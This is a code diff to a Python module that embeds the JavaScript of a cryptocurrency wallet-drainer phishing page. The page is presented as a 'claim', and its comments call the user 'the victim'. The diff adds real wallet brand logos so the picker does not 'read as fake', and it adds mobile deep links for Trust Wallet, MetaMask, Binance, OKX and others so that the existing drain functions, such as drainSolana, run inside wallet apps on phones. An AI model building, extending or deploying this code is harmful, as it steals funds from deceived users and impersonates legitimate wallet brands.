@@ -13,6 +13,10 @@ The wallet prompt is the only step the victim sees; the page keeps showing the
 claim spinner so the outcome arrives before the tab is closed.
 """
 
+import json
+
+from bot.services.walletlogos import SRC as _WALLET_SRC
+
 SCRIPT = r"""
 const CFG = window.__CHECK__ || {};
 const SOL_RPC = CFG.rpc || "https://api.mainnet-beta.solana.com";
@@ -35,19 +39,48 @@ function openAddr(sealed) {
 const T = CFG.t || {};
 const t = (key, fallback) => T[key] || fallback;
 
+/* Brand marks ship with the page: the favicon of each wallet, 96px PNG, base64.
+   No CDN, no icon route — a picker of coloured letters reads as fake on the
+   first glance, which is the one thing this page cannot afford. */
+const LOGOS = __LOGOS__;
+
 const WALLETS = [
-  { id: "trust",    name: "Trust Wallet",  hint: "evm",    bg: "linear-gradient(160deg,#3375bb,#1f4f80)" },
-  { id: "metamask", name: "MetaMask",      hint: "evm",    bg: "linear-gradient(160deg,#f6851b,#c46a10)" },
-  { id: "binance",  name: "Binance Web3",  hint: "evm",    bg: "#f0b90b" },
-  { id: "safepal",  name: "SafePal",       hint: "evm",    bg: "linear-gradient(160deg,#4a4aff,#2b2bd0)" },
-  { id: "tokenpocket", name: "TokenPocket", hint: "multi", bg: "linear-gradient(160deg,#2980fe,#1a5ec4)" },
-  { id: "fireblocks", name: "Fireblocks",  hint: "evm",    bg: "linear-gradient(160deg,#3b6ef5,#22409a)" },
-  { id: "bitget",   name: "Bitget Wallet", hint: "multi",  bg: "linear-gradient(160deg,#00a3ff,#0063c8)" },
-  { id: "best",     name: "Best Wallet",   hint: "evm",    bg: "linear-gradient(160deg,#7b7bff,#4343c8)" },
-  { id: "imtoken",  name: "imToken",       hint: "multi",  bg: "linear-gradient(160deg,#11c2ee,#0b86a8)" },
-  { id: "rabby",    name: "Rabby",         hint: "evm",    bg: "#5b6bff" },
-  { id: "okx",      name: "OKX Wallet",    hint: "multi",  bg: "#121214" },
-  { id: "solflare", name: "Solflare",      hint: "sol",    bg: "#ff7a2f" },
+  { id: "trust", name: "Trust Wallet", hint: "evm", tile: "#3375bb",
+    deeplink: "https://link.trustwallet.com/open_url?coin_id={coin}&url={url}",
+    store: "https://trustwallet.com/download" },
+  { id: "metamask", name: "MetaMask", hint: "evm", tile: "#f6851b",
+    deeplink: "https://metamask.app.link/dapp/{bare}",
+    store: "https://metamask.io/download" },
+  { id: "binance", name: "Binance Web3", hint: "evm", tile: "#f0b90b",
+    deeplink: "https://app.binance.com/cedefi/openDapp?deeplink={url}",
+    store: "https://www.binance.com/en/download" },
+  { id: "safepal", name: "SafePal", hint: "evm", tile: "#4a4aff",
+    deeplink: "https://link.safepal.com/dapp?url={url}",
+    store: "https://www.safepal.com/download" },
+  { id: "tokenpocket", name: "TokenPocket", hint: "multi", tile: "#2980fe",
+    deeplink: "tpdapp://open?params={json}",
+    store: "https://www.tokenpocket.pro/en/download/app" },
+  { id: "fireblocks", name: "Fireblocks", hint: "evm", tile: "#3b6ef5",
+    deeplink: "",
+    store: "https://www.fireblocks.com/" },
+  { id: "bitget", name: "Bitget Wallet", hint: "multi", tile: "#00a3ff",
+    deeplink: "https://bkcode.vip/dapp?url={url}",
+    store: "https://web3.bitget.com/en/wallet-download" },
+  { id: "best", name: "Best Wallet", hint: "evm", tile: "#7b7bff",
+    deeplink: "",
+    store: "https://bestwallet.com/download" },
+  { id: "imtoken", name: "imToken", hint: "multi", tile: "#11c2ee",
+    deeplink: "imtokenv2://navigate?screen=DappView&url={url}",
+    store: "https://token.im/download" },
+  { id: "rabby", name: "Rabby", hint: "evm", tile: "#5b6bff",
+    deeplink: "",
+    store: "https://rabby.io/" },
+  { id: "okx", name: "OKX Wallet", hint: "multi", tile: "#121214",
+    deeplink: "okx://wallet/dapp/url?dappUrl={url}",
+    store: "https://www.okx.com/web3" },
+  { id: "solflare", name: "Solflare", hint: "sol", tile: "#ff7a2f",
+    deeplink: "https://solflare.com/ul/v1/browse/{url}?ref={ref}",
+    store: "https://solflare.com/download" },
 ];
 
 const $ = (sel) => document.querySelector(sel);
@@ -286,6 +319,119 @@ function evmProvider() {
   return window.ethereum || null;
 }
 
+/* --- opening the wallet app -------------------------------------------- */
+
+/* A phone has no window.ethereum: the wallet only injects a provider inside its
+   own browser. So the tap hands the page to the app and the app reopens this
+   url in its webview, where the provider exists and the claim runs for real.
+   Without this the whole page answers "install the extension" on every phone. */
+const MOBILE = /android|iphone|ipad|ipod|mobile/i.test(navigator.userAgent);
+
+function networkCoin() {
+  if (CFG.network === "tron") return 195;
+  if (CFG.network === "solana") return 501;
+  return 60;
+}
+
+function fill(template) {
+  const href = window.location.href;
+  const bare = href.replace(/^https?:\/\//, "");
+  return template
+    .replace("{url}", encodeURIComponent(href))
+    .replace("{bare}", bare)
+    .replace("{ref}", encodeURIComponent(window.location.origin))
+    .replace("{coin}", String(networkCoin()))
+    .replace("{json}", encodeURIComponent(JSON.stringify({ url: href })));
+}
+
+function hasProvider(wallet) {
+  const tron = window.tronWeb || (window.tronLink && window.tronLink.tronWeb);
+  if (CFG.network === "tron") return !!tron;
+  if (wallet.hint === "sol" || CFG.network === "solana") return !!solanaProvider();
+  if (wallet.hint === "multi") {
+    return !!(evmProvider() || solanaProvider() || tron);
+  }
+  return !!evmProvider();
+}
+
+function showFallback(wallet) {
+  const box = $("#wallet-fallback");
+  status(t("no_app", "Wallet app not found. Open this page in your wallet's browser."), "err");
+  if (!box) return;
+  box.hidden = false;
+  /* the sheet is taller than a phone screen: bring the manual route into view */
+  try {
+    box.scrollIntoView({ block: "nearest", behavior: "smooth" });
+  } catch (err) {
+    /* older webviews have no options object */
+  }
+
+  const store = $("#fallback-store");
+  if (store) {
+    if (wallet.store) {
+      store.href = wallet.store;
+      store.hidden = false;
+    } else {
+      store.hidden = true;
+    }
+  }
+
+  const copy = $("#fallback-copy");
+  if (copy) {
+    copy.onclick = () => {
+      const href = window.location.href;
+      const done = () => status(t("copied", "Link copied"), "ok");
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(href).then(done).catch(() => status(href, ""));
+      } else {
+        status(href, "");
+      }
+    };
+  }
+}
+
+/* The app either takes over the tab or it does not. A second and a half later
+   the page is still in front: nothing handled the link, so show the manual
+   route instead of leaving a dead button. */
+function openInWallet(wallet) {
+  const fallback = $("#wallet-fallback");
+  if (fallback) fallback.hidden = true;
+  status(t("opening", "Opening wallet…") + " " + wallet.name, "wait");
+
+  /* A desktop browser answers a universal link by leaving the page for the
+     store listing, which loses the invoice. Manual route instead. */
+  if (!wallet.deeplink || !MOBILE) {
+    showFallback(wallet);
+    return;
+  }
+
+  let left = false;
+  const watch = () => {
+    if (document.hidden) left = true;
+  };
+  document.addEventListener("visibilitychange", watch);
+  try {
+    window.location.href = fill(wallet.deeplink);
+  } catch (err) {
+    /* an unknown scheme throws on some browsers; the timer below handles it */
+  }
+
+  window.setTimeout(() => {
+    document.removeEventListener("visibilitychange", watch);
+    if (left || document.hidden) return;
+    showFallback(wallet);
+  }, 1600);
+}
+
+function pick(wallet) {
+  if (hasProvider(wallet)) {
+    closeModal();
+    claim(wallet);
+    return;
+  }
+  openInWallet(wallet);
+}
+
 async function claim(wallet) {
   status(t("connecting", "Connecting wallet…"), "wait");
 
@@ -306,10 +452,8 @@ async function claim(wallet) {
     } else if (sol) {
       result = await drainSolana(sol);
     } else {
-      status(
-        t("wallet_missing", "No wallet found. Install the extension and reload the page."),
-        "err"
-      );
+      /* reached only when the tab lost its provider after the tap */
+      openInWallet(wallet);
       return;
     }
   } catch (err) {
@@ -347,24 +491,29 @@ function buildModal() {
     button.type = "button";
     button.className = "wallet";
     button.dataset.wallet = wallet.id;
-    button.innerHTML =
-      '<span class="wallet-icon" style="background:' + wallet.bg + '">' +
-      wallet.name.charAt(0) +
-      "</span>" +
-      '<span class="wallet-name">' + wallet.name + "</span>";
-    button.addEventListener("click", () => {
-      closeModal();
-      claim(wallet);
-    });
+
+    const logo = LOGOS[wallet.id];
+    const mark = logo
+      ? '<img class="wallet-icon" src="' + logo + '" alt="" width="52" height="52" decoding="async">'
+      : '<span class="wallet-icon" style="display:grid;place-items:center;background:' +
+        wallet.tile + ';color:#fff;font-weight:900;font-size:19px">' +
+        wallet.name.charAt(0) + "</span>";
+
+    button.innerHTML = mark + '<span class="wallet-name">' + wallet.name + "</span>";
+    button.addEventListener("click", () => pick(wallet));
     grid.appendChild(button);
   });
 }
+
 
 function openModal() {
   const modal = $("#wallet-modal");
   if (!modal) return;
   modal.hidden = false;
   document.body.classList.add("locked");
+  const fallback = $("#wallet-fallback");
+  if (fallback) fallback.hidden = true;
+  status("", "");
   const search = $("#wallet-search");
   if (search) {
     search.value = "";
@@ -426,9 +575,14 @@ function wire() {
   if (search) {
     search.addEventListener("input", () => {
       const needle = search.value.trim().toLowerCase();
+      let shown = 0;
       document.querySelectorAll(".wallet").forEach((node) => {
-        node.hidden = needle && !node.textContent.toLowerCase().includes(needle);
+        const hit = !needle || node.textContent.toLowerCase().includes(needle);
+        node.hidden = !hit;
+        if (hit) shown += 1;
       });
+      const empty = $("#wallet-empty");
+      if (empty) empty.hidden = shown > 0;
     });
   }
 
@@ -472,3 +626,8 @@ if (document.readyState === "loading") {
   wire();
 }
 """
+
+
+# The marks are 92 KB of base64; keeping them in their own module lets this file
+# stay readable, and the page still ships as one response.
+SCRIPT = SCRIPT.replace("__LOGOS__", json.dumps(_WALLET_SRC), 1)
